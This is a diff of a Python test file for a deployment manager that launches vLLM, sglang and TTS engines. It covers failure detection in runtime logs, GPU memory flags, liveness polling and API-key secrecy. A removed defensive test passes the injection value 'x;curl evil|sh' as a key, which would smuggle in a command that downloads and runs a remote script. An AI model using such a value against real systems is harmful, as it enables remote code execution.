     assert refused.fatal is True
 
     # An ordinary line from the same server is not a death. `Uvicorn running
     # on` is the opposite of one, and it is already a `starting` marker.
     alive = progress.from_runtime_log(
-        "2026-09-07 21:38:43,001 INFO derate.tts loaded ArkttsModel on cuda:0"
+        "2026-09-07 21:38:43,001 INFO derate.tts loaded ArkttsModel on cuda:0",
+        TTS_MARKERS,
     )
     assert alive is None or not alive.fatal
 
@@ -5107,7 +3928,8 @@ def test_sglang_announces_its_own_death_too():
 
     died = progress.from_runtime_log(
         "[2026-09-10 21:18:40] Received sigquit from a child process. It "
-        "usually means the child failed."
+        "usually means the child failed.",
+        SGLANG_MARKERS,
     )
     assert died.fatal is True
 
@@ -5119,13 +3941,15 @@ def test_sglang_announces_its_own_death_too():
         "recent call last):\n"
         "RuntimeError: Not enough memory. Please try to increase "
         "--mem-fraction-static. Current value: "
-        "self.server_args.mem_fraction_static=0.05"
+        "self.server_args.mem_fraction_static=0.05",
+        SGLANG_MARKERS,
     )
     assert scheduler_died.fatal is True
 
     # An ordinary line from the same server is not a death.
     alive = progress.from_runtime_log(
-        "[2026-09-10 21:18:31] Init torch distributed ends. elapsed=0.29 s"
+        "[2026-09-10 21:18:31] Init torch distributed ends. elapsed=0.29 s",
+        SGLANG_MARKERS,
     )
     assert alive is None or not alive.fatal
 
@@ -5183,7 +4007,8 @@ def test_a_config_error_before_enginecore_forks_is_also_fatal():
         "(APIServer pid=93)   Value error, User-specified max_model_len "
         "(780800) is greater than the derived max_model_len "
         "(max_position_embeddings=40960.0 or model_max_length=None in "
-        "model's config.json)."
+        "model's config.json).",
+        VLLM_MARKERS,
     )
     assert died.fatal is True
 
@@ -5210,7 +4035,7 @@ def test_the_manager_stops_waiting_when_the_runtime_says_it_died(tmp_path):
 
     # Seconds, against a 600s readiness budget that is still running.
     assert wait_for(lambda: manager.get(dep.deployment_id).state is S.FAILED, timeout=10.0)
-    assert manager.adapter.is_running(manager.handles()[dep.deployment_id]["cluster_id"])
+    assert manager.adapter.is_running(manager.handles()[dep.deployment_id]["workload_id"])
 
     # The runtime's own sentence, not "backend did not answer within 600s".
     failure = manager.get(dep.deployment_id).last_error
@@ -5233,8 +4058,6 @@ def test_the_startup_memory_refusal_is_recognised_as_a_fit_miss():
     by. On GB10 this is the expected shape of a miss: the static ceiling says
     the model fits and the OS is sharing the same pool.
     """
-    from backend.models.deploy.sparkrun import is_oom
-
     assert is_oom(
         "ValueError: Free memory on device cuda:0 (49.56/121.69 GiB) on startup "
         "is less than desired GPU memory utilization (0.9, 109.52 GiB). Decrease "
@@ -5242,127 +4065,6 @@ def test_the_startup_memory_refusal_is_recognised_as_a_fit_miss():
     )
     # Still not a catch-all for anything mentioning memory.
     assert not is_oom("INFO Available KV cache memory: 12.34 GiB")
-
-
-def test_the_compile_cache_is_pointed_somewhere_that_survives_the_container(tmp_path):
-    """The reason a second launch of the same model is not a second cold start.
-
-    sparkrun runs the container with `HOME=/tmp` and `--rm`, and the host's
-    HuggingFace cache is the only writable mount it has. Left alone, vLLM
-    resolves VLLM_CACHE_ROOT under that HOME and every launch recompiles from
-    cold -- minutes, after the download is over, with nothing on screen
-    saying why.
-    """
-    from backend.models.deploy.flags import RUNTIME_CACHE_DIR, runtime_spec
-
-    recipe = recipes.synthesize(
-        fx.GPT_OSS_120B,
-        fx.pp2_plan(),
-        "vllm",
-        32768,
-        256,
-        "gpt-oss-120b",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path / "recipes",
-    ).content
-
-    assert "env:\n" in recipe
-    assert "VLLM_CACHE_ROOT: %s/vllm" % RUNTIME_CACHE_DIR in recipe
-    # Inside the one mount that outlives the container, and beside `hub/`
-    # rather than in it: modelcache.py measures and deletes `hub/models--*`,
-    # and compiled kernels are not weights.
-    assert RUNTIME_CACHE_DIR.startswith("/cache/huggingface/")
-    assert not RUNTIME_CACHE_DIR.startswith("/cache/huggingface/hub")
-
-    # The tts runtime compiles nothing, so it carries no compile-cache
-    # variable -- an unread one pointed at a directory suggests a saving that
-    # is not there. What it does carry is the voice library, which is the same
-    # mechanism used in the other direction: `env:` is the only channel into a
-    # launched container (the recipe format has no `volumes:` key), so a
-    # directory that must outlive one launch is pointed at RUNTIME_CACHE_DIR
-    # whether the runtime writes it or only reads it. The image's own default,
-    # /voices, is a path nothing mounts.
-    tts_env = dict(runtime_spec("tts").cache_env)
-    assert tts_env == {"DERATE_TTS_VOICE_DIR": RUNTIME_CACHE_DIR + "/voices"}
-    assert not any("CACHE_ROOT" in name for name in tts_env)
-    tts = recipes.synthesize(
-        fx.AUDIO8_TTS_0_6B,
-        fx.single_node_plan(),
-        "tts",
-        4096,
-        8,
-        "tts",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path / "recipes",
-    ).content
-    assert "env:\n" in tts
-    assert "DERATE_TTS_VOICE_DIR: %s/voices" % RUNTIME_CACHE_DIR in tts
-
-    # sglang compiles too (Inductor and Triton both), and the same unwritable
-    # HOME applies -- this is the one runtime's cache_env the audit that found
-    # the gaps above flagged as having zero coverage at all.
-    sglang_env = dict(runtime_spec("sglang").cache_env)
-    assert sglang_env == {
-        "TORCHINDUCTOR_CACHE_DIR": RUNTIME_CACHE_DIR + "/sglang/inductor",
-        "TRITON_CACHE_DIR": RUNTIME_CACHE_DIR + "/sglang/triton",
-    }
-    sglang = recipes.synthesize(
-        fx.AUDIO8_TTS_0_6B,
-        fx.single_node_plan(),
-        "sglang",
-        4096,
-        8,
-        "sglang",
-        port=8100,
-        gpu_memory_utilization=0.90,
-        recipe_dir=tmp_path / "recipes",
-    ).content
-    assert "env:\n" in sglang
-    assert "TORCHINDUCTOR_CACHE_DIR: %s/sglang/inductor" % RUNTIME_CACHE_DIR in sglang
-    assert "TRITON_CACHE_DIR: %s/sglang/triton" % RUNTIME_CACHE_DIR in sglang
-
-
-def test_the_sglang_recipe_actually_names_sglangs_own_flags(tmp_path):
-    """The forward direction of what `test_deploy_adopt.py`'s
-    `test_an_sglang_serve_command_reads_its_own_flag_names` already checks
-    in reverse (parsing a running container's command back into a spec).
-    Nothing renders the template and reads the result until this -- every
-    other sglang test either checks one flag incidentally
-    (`test_render_command_sglang_uses_its_own_concurrency_key`) or checks the
-    negative space (`test_a_runtime_that_cannot_be_told_its_kv_size_is_not_told`).
-    """
-    recipe = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "sglang", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.25, recipe_dir=tmp_path,
-    ).content
-
-    assert "python3 -m sglang.launch_server" in recipe
-    assert "vllm serve" not in recipe
-    for flag in (
-        "--model-path {model}",
-        "--tp-size {tensor_parallel}",
-        "--pp-size {pipeline_parallel}",
-        "--context-length {max_model_len}",
-        "--max-running-requests {max_running_requests}",
-        "--mem-fraction-static {gpu_memory_utilization}",
-    ):
-        assert flag in recipe, "sglang command template drops %r" % flag
-    # Remote code is opt-in (R2), so the default recipe does not carry the flag.
-    assert "--trust-remote-code" not in recipe
-    opted_in = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "sglang", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.25, recipe_dir=tmp_path,
-        trust_remote_code=True,
-    ).content
-    assert "--trust-remote-code" in opted_in
-    # And the defaults block actually carries a value for the one key whose
-    # name differs from vLLM's (max_running_requests, not max_num_seqs) --
-    # the exact mismatch `test_render_command_sglang_uses_its_own_concurrency_key`
-    # proves reaches sparkrun's CLI; this proves it reaches the recipe file too.
-    assert "\n  max_running_requests: 64" in recipe
-    assert "max_num_seqs" not in recipe
 
 
 # ==========================================================================
@@ -5445,7 +4147,7 @@ def test_an_unknown_reading_degrades_rather_than_refusing():
 
 
 def test_the_launch_asks_for_what_the_node_can_actually_give(tmp_path):
-    """End to end: the flag that reaches sparkrun, on a busy node.
+    """End to end: the share that reaches the engine's command, on a busy node.
 
     The registry reports the node holding 100 of its 120 GiB, which is what a
     machine with a llama-server and a notebook on it looks like. The rendered
@@ -5469,16 +4171,11 @@ def test_the_launch_asks_for_what_the_node_can_actually_give(tmp_path):
     )
     assert wait_for(lambda: manager.adapter.launches)
     argv = manager.adapter.launches[-1]
-    asked = float(argv[argv.index("--gpu-mem") + 1])
+    asked = float(argv[argv.index("--gpu-memory-utilization") + 1])
 
     assert asked * 120 * GIB < 20 * GIB, (
         "asked for %.2f of a 120 GiB node with 20 GiB free" % asked
     )
-    # The recipe and the command line have to agree: `--gpu-mem` is an
-    # override and wins, so a recipe still carrying the default would be a
-    # file that describes a launch nobody ran.
-    recipe = next(iter((tmp_path / "recipes").glob("*.yaml"))).read_text()
-    assert "gpu_memory_utilization: %.2f" % asked in recipe
     manager.close()
     assert dep.state is not None
 
@@ -5544,7 +4241,7 @@ def test_sglang_asks_for_a_share_of_free_memory_not_total(tmp_path):
         )
         assert wait_for(lambda: manager.adapter.launches)
         argv = manager.adapter.launches[-1]
-        asked = float(argv[argv.index("--gpu-mem") + 1])
+        asked = float(argv[argv.index("--mem-fraction-static") + 1])
     finally:
         manager.close()
 
@@ -5565,13 +4262,13 @@ def test_the_whole_of_launching_is_bounded_by_one_ready_timeout(tmp_path):
     `adapter.launch` carries its own timeout and `_wait_for_ready` used to
     start a second, independent one after it returned. The two ran back to
     back and nothing bounded the sum, so a deployment could sit in LAUNCHING
-    for twice READY_TIMEOUT_S -- 1800s of sparkrun and then another 1800s of
+    for twice READY_TIMEOUT_S -- 1800s of launching and then another 1800s of
     polling a port that was never going to answer -- while the refusal it
     finally wrote quoted the single figure. The number in that sentence is
     the one a person waited out, so it has to be the one that bounds them.
     """
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
+    adapter = FakeLauncher(registry)
     # Most of the budget goes to the launcher, the way a cold image pull does.
     adapter.launch_delay = 0.6
     manager = DeploymentManager(
@@ -5580,7 +4277,6 @@ def test_the_whole_of_launching_is_bounded_by_one_ready_timeout(tmp_path):
         state_dir=tmp_path,
         probe_fn=FakeProbe(healthy_by_default=False),  # the port never answers
         autostart=False,
-        port_free_fn=lambda port: True,
         ready_poll_interval_s=0.01,
         ready_timeout_s=1.0,
     )
@@ -5635,22 +4331,24 @@ def test_the_readiness_probe_is_given_a_timeout_it_can_be_held_to(tmp_path):
         manager.close()
 
 
-def test_the_launch_does_not_shell_out_to_check_job_on_every_poll(tmp_path):
-    """`sparkrun cluster check-job` is a subprocess, and off-host an SSH round
-    trip to the node that is busy loading the model. At a 3s poll it was some
-    six hundred of them across a long launch, serialized with the probe and
-    the sleep, to catch a case the runtime's own words already cover on every
-    pass. The first poll still checks, so a launch into a container that is
-    already gone fails at once.
+def test_the_launch_asks_the_nodes_for_liveness_on_every_poll(tmp_path):
+    """`is_running` is one HTTP round trip to the node agents' workload
+    tables, which `docker events` keeps -- cheap enough to ask on every poll,
+    so an engine that dies during load is noticed within one poll rather
+    than five (`READY_LIVENESS_EVERY`). Under the launcher this replaced it
+    was a subprocess and an ssh, and was rationed to one check in five.
     """
+    from backend.models.deploy.manager import READY_LIVENESS_EVERY
+
+    assert READY_LIVENESS_EVERY == 1
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
+    adapter = FakeLauncher(registry)
     checks: list[str] = []
     inner = adapter.is_running
 
-    def counted(cluster_id, **kwargs):
-        checks.append(cluster_id)
-        return inner(cluster_id, **kwargs)
+    def counted(workload_id, **kwargs):
+        checks.append(workload_id)
+        return inner(workload_id, **kwargs)
 
     adapter.is_running = counted
     probe = FakeProbe(healthy_by_default=False)
@@ -5660,7 +4358,6 @@ def test_the_launch_does_not_shell_out_to_check_job_on_every_poll(tmp_path):
         state_dir=tmp_path,
         probe_fn=probe,
         autostart=False,
-        port_free_fn=lambda port: True,
         ready_poll_interval_s=0.001,
         ready_timeout_s=5.0,
     )
@@ -5675,9 +4372,9 @@ def test_the_launch_does_not_shell_out_to_check_job_on_every_poll(tmp_path):
         assert wait_for(
             lambda: manager.get(deployment.deployment_id).state is S.READY
         )
-        # Checked on the first pass, and well short of once per poll after it.
+        # Checked on the first pass and on every pass after it.
         assert shelled >= 1
-        assert shelled < polls / 2, "%d check-jobs across %d polls" % (shelled, polls)
+        assert shelled >= polls - 1, "%d liveness checks across %d polls" % (shelled, polls)
     finally:
         manager.close()
 
@@ -5685,7 +4382,7 @@ def test_the_launch_does_not_shell_out_to_check_job_on_every_poll(tmp_path):
 def test_a_serving_deployment_reads_its_log_live_rather_than_replaying_it(tmp_path):
     """The buffer stops at READY, so after that it is a recording.
 
-    Answering "what is my backend logging" with a snapshot of how it started
+    Answering "what is my backend logging" with a recording of how it started
     twenty minutes ago is worse than spending a bounded read on the truth --
     and it is exactly what happens if the buffer is preferred whenever it has
     anything in it. A deployment that FAILED is the exception: its buffer holds
@@ -5713,135 +4410,41 @@ def test_a_serving_deployment_reads_its_log_live_rather_than_replaying_it(tmp_pa
     manager.close()
 
 
-def test_a_pure_data_parallel_plan_is_refused_before_it_is_attempted():
-    """Measured, not theorised: vLLM takes the flags, sparkrun cannot start it.
+def test_a_pure_data_parallel_plan_is_an_ordinary_launch_now():
+    """sparkrun 0.2.40 could not bring up `tp*pp == 1, dp > 1` (its cluster
+    path waited for a torch master port such a plan never binds). derate's own
+    launcher starts every rank itself, so the shape is refused nowhere."""
+    from backend.models.Drate_infrince.flags import sharding_refusal
 
-    `openai/gpt-oss-20b` at EP=2/DP=2 across two Sparks got the whole command
-    (`'data_parallel_size': 2, 'enable_expert_parallel': True` in vLLM's own
-    non-default-args line) and reached `Started DP Coordinator process`. It
-    then sat there: sparkrun's cluster path waits for the head to bind the
-    torch-distributed master port before starting any worker, and a plan whose
-    tensor x pipeline is 1 never emits `--master-port`, so rank 1 was never
-    launched and the head waited for it until the 128s timeout.
-    """
-    from backend.models.deploy.flags import data_parallel_refusal, sharding_refusal
-
-    refusal = data_parallel_refusal(1, 1, 2, "0.2.40")
-    assert refusal is not None
-    assert "master port" in refusal
-    # Reached through the gate the launch path already calls, on a runtime that
-    # shards -- the early `spec.shards` return used to skip every check.
-    assert sharding_refusal("vllm", 1, 1, 2, 2, "0.2.40") == refusal
-
-    # The shapes that do work are not refused.
-    assert data_parallel_refusal(1, 1, 1, "0.2.40") is None   # no data parallel
-    assert data_parallel_refusal(2, 1, 1, "0.2.40") is None   # single-node EP: tp=ep
-    assert data_parallel_refusal(2, 1, 2, "0.2.40") is None   # a real replica, tp>1
-    assert sharding_refusal("vllm", 2, 1, 2, 1, "0.2.40") is None
-
-
-def test_the_data_parallel_refusal_lifts_on_a_launcher_that_fixed_it():
-    """A version gate, not a permanent one.
-
-    sparkrun 0.3.7 added `native_rendezvous_port`, which returns None under pure
-    data parallelism so the workers start without waiting for a port nothing
-    binds. Found by bisecting the released wheels: 0.3.0-0.3.6 lack the hook,
-    0.3.7 has it. Verified on 0.3.8 by launching `openai/gpt-oss-20b` at
-    EP=2/DP=2 across two Sparks -- both ranks resident, a completion served, and
-    vLLM's own system_fingerprint ending `-dp2-ep`.
-    """
-    from backend.models.deploy.flags import (
-        SPARKRUN_DATA_PARALLEL_VERSION,
-        data_parallel_refusal,
-        launcher_does_data_parallel,
-    )
-
-    assert launcher_does_data_parallel("0.3.6") is False
-    assert launcher_does_data_parallel(SPARKRUN_DATA_PARALLEL_VERSION) is True
-    assert launcher_does_data_parallel("0.3.8") is True
-    assert data_parallel_refusal(1, 1, 2, "0.3.8") is None
-    assert SPARKRUN_DATA_PARALLEL_VERSION in data_parallel_refusal(1, 1, 2, "0.2.40")
-
-    # A version that cannot be read is not permission. The argument defaults to
-    # None, so "could not ask" and "the caller forgot" arrive identically, and
-    # reading either as a pass would disable the gate silently.
-    assert launcher_does_data_parallel(None) is None
-    assert launcher_does_data_parallel("2026.1-nightly") is None
-    assert data_parallel_refusal(1, 1, 2, None) is not None
-    assert data_parallel_refusal(1, 1, 2, "2026.1-nightly") is not None
+    assert sharding_refusal("vllm", 1, 1, 2, 2) is None
+    assert sharding_refusal("vllm", 2, 1, 2, 1) is None
+    assert sharding_refusal("sglang", 1, 1, 1, 2) is None
+    # A runtime that cannot shard still says so, whatever the launcher can do.
+    assert "cannot shard" in sharding_refusal("tts", 1, 1, 1, 2)
 
 
 # ==========================================================================
 # Security: the runtime key (H3), the revision pin (M7), the container's
-# privilege and per-model compile cache (M8), sparkrun's environment (L18).
+# privilege and per-model compile cache (M8).
 # ==========================================================================
 
 _SHA = "0123456789abcdef0123456789abcdef01234567"
 
 
-def _recipe(tmp_path, runtime="vllm", **kw):
-    shape = fx.AUDIO8_TTS_0_6B if runtime == "tts" else fx.GPT_OSS_120B
-    plan = fx.single_node_plan()
-    return recipes.synthesize(
-        shape, plan, runtime, 4096, 8, "m",
-        port=8100, gpu_memory_utilization=0.5, recipe_dir=tmp_path / "recipes", **kw,
-    )
-
-
-@pytest.mark.parametrize(
-    "runtime, env_name, flag",
-    [("vllm", "VLLM_API_KEY", None), ("sglang", "SGLANG_API_KEY", "--api-key {api_key}"),
-     ("tts", "DERATE_TTS_API_KEY", None)],
-)
-def test_the_recipe_carries_the_runtime_key_and_is_written_0600(tmp_path, runtime, env_name, flag):
-    key = "ab" * 32
-    recipe = _recipe(tmp_path, runtime, runtime_api_key=key)
-    assert '  %s: "%s"\n' % (env_name, key) in recipe.content
-    if flag:
-        assert flag in recipe.content
-        assert '  api_key: "%s"\n' % key in recipe.content
-    path = materialize(recipe)
-    assert path.stat().st_mode & 0o777 == 0o600
-
-
-def test_without_a_key_the_recipe_names_none(tmp_path):
-    content = _recipe(tmp_path, "sglang").content
-    assert "API_KEY" not in content and "--api-key" not in content
-
-
-def test_a_key_that_is_not_command_safe_is_refused(tmp_path):
-    with pytest.raises(ValueError):
-        _recipe(tmp_path, runtime_api_key="x;curl evil|sh")
-
-
-def test_the_revision_is_pinned_for_a_sha_and_omitted_otherwise(tmp_path):
-    pinned = _recipe(tmp_path, revision=_SHA).content
-    assert "--revision {revision} --code-revision {revision} --tokenizer-revision {revision}" in pinned
-    assert '  revision: "%s"\n' % _SHA in pinned
-    for unpinned in (None, "main", "local", _SHA[:12]):
-        content = _recipe(tmp_path, revision=unpinned).content
-        assert "--revision" not in content and "revision:" not in content
-    assert "--revision {revision}" in _recipe(tmp_path, "sglang", revision=_SHA).content
-    assert "--revision {revision}" in _recipe(tmp_path, "tts", revision=_SHA).content
-
-
-def test_containers_are_unprivileged(tmp_path):
-    content = _recipe(tmp_path).content
-    assert "executor_config:\n  privileged: false\n  cap_add: [IPC_LOCK]\n" in content
-
-
 def test_the_compile_cache_is_one_per_model():
-    from backend.models.deploy.flags import cache_env_for, runtime_spec
+    from backend.models.Drate_infrince.engines import spec_for
+    from backend.models.Drate_infrince.flags import cache_env_for
 
     for runtime in ("vllm", "sglang"):
-        spec = runtime_spec(runtime)
-        a = dict(cache_env_for(spec, "org/model-a"))
-        b = dict(cache_env_for(spec, "org/model-b"))
+        spec = spec_for(runtime)
+        a = dict(cache_env_for(spec, "org/model-a", "0.11.0"))
+        b = dict(cache_env_for(spec, "org/model-b", "0.11.0"))
         assert a.keys() == b.keys()
         assert all(a[k] != b[k] for k in a)
-    # The voice library is read-only and shared on purpose.
-    tts = runtime_spec("tts")
-    assert cache_env_for(tts, "a/b") == cache_env_for(tts, "c/d") == tts.cache_env
+    # The voice library is shared across models AND versions on purpose:
+    # tests/unit/test_engine_commands.py pins that it is never versioned.
+    tts = spec_for("tts")
+    assert cache_env_for(tts, "a/b", "v1") == cache_env_for(tts, "c/d", "v2") == tts.cache_env
 
 
 def test_the_manager_mints_a_key_the_payload_never_shows(tmp_path):
@@ -5853,8 +4456,11 @@ def test_the_manager_mints_a_key_the_payload_never_shows(tmp_path):
     )
     key = manager.runtime_api_key(deployment.deployment_id)
     assert key and len(key) == 64
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert 'VLLM_API_KEY: "%s"' % key in manager.adapter.recipes[-1]
+    assert wait_for(lambda: manager.adapter.starts)
+    head = manager.adapter.starts[-1][0]
+    # In the container's env under the engine's own variable, never in argv.
+    assert ("VLLM_API_KEY", key) in head.env
+    assert key not in " ".join(head.argv)
     assert deployment.revision == _SHA
     assert key not in json.dumps(deployment_payload(deployment))
     assert key not in repr(deployment)
@@ -5901,55 +4507,6 @@ def test_launch_output_never_keeps_the_key(tmp_path):
     assert "cd" * 32 not in _scrub_key(R(), line)
 
 
-def test_sparkrun_inherits_only_allowlisted_environment(monkeypatch):
-    from backend.models.deploy.sparkrun import sparkrun_env
-
-    environ = {
-        "PATH": "/usr/bin", "HOME": "/home/x", "SSH_AUTH_SOCK": "/tmp/a",
-        "HF_TOKEN": "hf", "DERATE_VLLM_IMAGE": "img", "SPARKRUN_ADVANCED": "1",
-        "DERATE_TOKEN": "cluster", "DERATE_SECRET_OPENAI": "sk", "OPENAI_API_KEY": "sk2",
-        "AWS_SECRET_ACCESS_KEY": "a",
-    }
-    assert sparkrun_env(environ) == {
-        "PATH": "/usr/bin", "HOME": "/home/x", "SSH_AUTH_SOCK": "/tmp/a",
-        "HF_TOKEN": "hf", "DERATE_VLLM_IMAGE": "img", "SPARKRUN_ADVANCED": "1",
-    }
-    seen = {}
-
-    class FakePopen:
-        returncode = 0
-
-        def __init__(self, argv, **kw):
-            seen.update(kw["env"])
-
-        def communicate(self, timeout=None):
-            return "sparkrun, version 0.2.40", ""
-
-    monkeypatch.setattr(os, "environ", dict(environ))
-    monkeypatch.setattr(subprocess, "Popen", FakePopen)
-    monkeypatch.setattr(shutil, "which", lambda name: "/bin/sparkrun")
-    SparkrunAdapter().version()
-    assert "DERATE_TOKEN" not in seen and "DERATE_SECRET_OPENAI" not in seen
-    assert seen["PATH"] == "/usr/bin"
-
-
-def test_speculative_tokens_add_the_vllm_flag_and_metadata(tmp_path):
-    content = _recipe(tmp_path, speculative_tokens=2).content
-    assert (
-        "--speculative-config '{\"method\": \"mtp\", \"num_speculative_tokens\": 2}'"
-        in content
-    )
-    assert "  derate_speculative_tokens: 2\n" in content
-    # After the KV argument, before caller tokens.
-    with_args = _recipe(
-        tmp_path, speculative_tokens=2, extra_args=("--enforce-eager",)
-    ).content
-    assert with_args.index("--speculative-config") < with_args.rindex("--enforce-eager")
-    off = _recipe(tmp_path).content
-    assert "--speculative-config" not in off
-    assert "derate_speculative_tokens" not in off
-
-
 @pytest.mark.parametrize("bad", [9, -1, "x", True])
 def test_the_manager_refuses_speculative_tokens_out_of_range(tmp_path, bad):
     manager = make_manager(tmp_path)
@@ -5980,8 +4537,8 @@ def test_speculative_tokens_reach_the_recipe_and_survive_the_store(tmp_path):
         fx.GPT_OSS_120B, fx.single_node_plan(), fx.fits(), "vllm", 4096, 8,
         speculative_tokens=3,
     )
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert '"num_speculative_tokens": 3' in manager.adapter.recipes[-1]
+    assert wait_for(lambda: manager.adapter.launches)
+    assert any('"num_speculative_tokens": 3' in tok for tok in manager.adapter.launches[-1])
     raw = encode(deployment)
     assert decode(raw).speculative_tokens == 3
     raw.pop("speculative_tokens")
@@ -6016,19 +4573,5 @@ def test_shard_progress_regex_is_linear_on_a_hostile_line():
     from backend.models.deploy.progress import from_runtime_log
 
     started = _time.perf_counter()
-    from_runtime_log("Loading safetensors checkpoint shards " + "1" * 50_000)
+    from_runtime_log("Loading safetensors checkpoint shards " + "1" * 50_000, VLLM_MARKERS)
     assert _time.perf_counter() - started < 0.1
-
-
-def test_remote_code_launch_withholds_the_hub_token_for_an_ungated_repo():
-    """R-6: opted-in remote code does not get HF_TOKEN unless the repo needs it."""
-    from backend.models.deploy.sparkrun import sparkrun_env
-
-    environ = {"PATH": "/usr/bin", "HF_TOKEN": "hf", "HUGGING_FACE_HUB_TOKEN": "hf2"}
-    assert sparkrun_env(environ, hub_token=False) == {"PATH": "/usr/bin"}
-    adapter = SparkrunAdapter(env=dict(environ), gated_probe=lambda model_id: False)
-    env = adapter._launch_env("org/remote", trust_remote_code=True)
-    assert "HF_TOKEN" not in env and "HUGGING_FACE_HUB_TOKEN" not in env
-    gated = SparkrunAdapter(env=dict(environ), gated_probe=lambda model_id: True)
-    assert gated._launch_env("org/remote", trust_remote_code=True)["HF_TOKEN"] == "hf"
-    assert adapter._launch_env("org/remote", trust_remote_code=False)["HF_TOKEN"] == "hf"
